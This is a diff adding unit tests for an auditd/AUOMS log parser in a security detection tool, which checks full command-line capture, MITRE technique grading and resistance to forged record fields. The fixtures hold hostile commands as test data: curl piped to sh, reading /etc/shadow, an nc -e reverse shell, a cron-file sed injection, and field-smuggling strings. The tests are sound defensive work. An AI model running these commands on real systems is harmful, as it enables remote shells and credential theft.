@@ -219,6 +219,73 @@ describe("parseAuditdLog — AUOMS records (#2098)", () => {
   });
 });
 
+describe("parseAuditdLog — the whole command of a collector record (#4207)", () => {
+  // The collector does not escape the command's own quotes, and writes `redactors=` straight after it.
+  const LAYOUT = " redactors= containerid=";
+  const record = (cmdline: string, { after = `"${LAYOUT}`, node = "node=db01 ", success = "yes" } = {}) =>
+    `type=AUOMS_EXECVE audit(1764928800.123:7001): SchemaVersion="1" ${node}syscall=execve success=${success} exit=0 pid=10 user=root uid=0 comm="x" exe="/usr/bin/x" cmdline="${cmdline}${after}`;
+  const one = (line: string) => parseAuditdLog(line).events[0];
+  const SHADOW = String.raw`sh -c "echo \"start\" mode=fast; cat /etc/shadow > /tmp/s"`;
+
+  it.each([
+    [
+      'docker run -e "GREETING=hello world" --name=web01 alpine sh -c "curl http://example.com/x | sh"',
+      ["T1059.004", "T1105"],
+    ],
+    [SHADOW, ["T1003.008"]],
+    ['bash -c "id" x=1 "nc -e /bin/sh 192.0.2.7 4444"', ["T1059.004", "T1571"]],
+    // The collector's own field names, written inside the command to end it early.
+    [String.raw`sh -c "echo \" redactors= containerid=; cat /etc/shadow"`, ["T1003.008"]],
+  ])("stores and grades %s", (cmdline, techniques) => {
+    const e = one(record(cmdline));
+    expect(e.description).toContain(`cmd=${cmdline} @ db01`);
+    expect(e.canonical?.process?.commandLine).toBe(cmdline);
+    expect(e.severity).toBe("Medium");
+    expect(e.mitreTechniques).toEqual(expect.arrayContaining(techniques));
+  });
+
+  it.each([
+    ["the older layout, without redactors=", '" containerid='],
+    ["the command as the last field", '"'],
+    ["a quoted field between redactors= and containerid=", '" redactors= ocomm="x" containerid='],
+    ["a record cut before the closing quote", ""],
+  ])("reads the whole command from %s", (_layout, after) => {
+    // Without its own last quote, so the closing quote of the field is the only one at the end.
+    const cmdline = 'bash -c "echo hello" mode=fast; cat /etc/shadow';
+    const e = one(record(cmdline, { after }));
+    expect(e.canonical?.process?.commandLine).toBe(cmdline);
+    expect(e.severity).toBe("Medium");
+    expect(e.mitreTechniques).toContain("T1003.008");
+  });
+
+  it("does not read the words of a command as fields of the record", () => {
+    const cmdline = 'bash -c "x" res=failed addr=198.51.100.9 hostname=evil.example.test key=k1';
+    const { events, iocs } = parseAuditdLog(record(cmdline));
+    expect(events[0].description).toBe(
+      `auditd Command executed (AUOMS_EXECVE) — acct=root | cmd=${cmdline} @ db01`,
+    );
+    expect(events[0].canonical?.event.outcome).toBeUndefined();
+    expect(events[0].srcIp).toBeUndefined();
+    expect(events[0].canonical?.network).toBeUndefined();
+    expect(iocs.map((i) => i.value)).not.toContain("198.51.100.9");
+    expect(iocs.map((i) => i.value)).not.toContain("evil.example.test");
+  });
+
+  it("takes the machine from the record, never from the command", () => {
+    const cmdline = 'sh -c "x" node=web02 "; id"';
+    const unnamed = parseAuditdLog(record(cmdline, { node: "" }));
+    expect(unnamed.events[0].asset).toBeUndefined();
+    expect(unnamed.hostname).toBe("");
+    expect(one(record(cmdline)).asset).toBe("db01");
+  });
+
+  it("keeps the record's own failed result", () => {
+    const e = one(record('bash -c "x" success=yes', { success: "no" }));
+    expect(e.description).toContain(" | res=failed");
+    expect(e.canonical?.event.outcome).toBe("failed");
+  });
+});
+
 describe("parseAuditdLog — a leading node= prefix (#3369)", () => {
   const nodeLog = [
     'node=web-01.example.test type=SYSCALL msg=audit(1764928800.123:4567): arch=c000003e syscall=59 success=yes exit=0 pid=2271 uid=0 comm="curl" exe="/usr/bin/curl"',
@@ -468,10 +535,10 @@ describe("parseAuditdLog — hex values, the machine in the key and calm grades 
     expect(e.mitreTechniques).toContain("T1053.003");
   });
 
-  it("still raises a command whose stored text ends inside a quoted argument", () => {
+  it("raises and shows the whole of a command with a quote before a name=value word", () => {
     const cmdline = String.raw`sed $'1i\' /etc/cron.hourly/0anacron:\" k=v\n1e id'`;
     const e = one(auoms("/usr/bin/sed", cmdline));
-    expect(e.description).not.toContain("1e id"); // the reader cut it, so the rest is not on the row
+    expect(e.description).toContain(cmdline);
     expect(e.severity).toBe("Medium");
     expect(e.mitreTechniques).toContain("T1053.003");
   });
